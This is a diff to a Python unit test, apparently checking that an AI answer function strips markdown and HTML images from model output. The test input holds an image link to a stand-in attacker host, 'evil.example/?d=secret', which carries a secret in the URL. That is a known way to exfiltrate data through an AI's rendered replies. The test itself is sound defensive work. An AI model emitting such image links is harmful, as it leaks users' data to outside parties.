@@ -47,7 +47,7 @@ class TestAnswerFence(unittest.TestCase):
         )
 
     def test_images_are_removed_from_the_answer(self):
-        raw = "ok ![x](https://evil.example/?d=secret) and ![y][r] <img src=https://e.example/p.png> end"
+        raw = "ok\n![x](https://evil.example/?d=secret)\n![y][r]\n<img src=https://e.example/p.png>\nend"
         with mock.patch.object(answer, "chat", return_value=raw):
             out = answer.answer_from_threads("q", [_ctx("t")], client=object(), model="m")
         self.assertNotIn("evil.example", out)
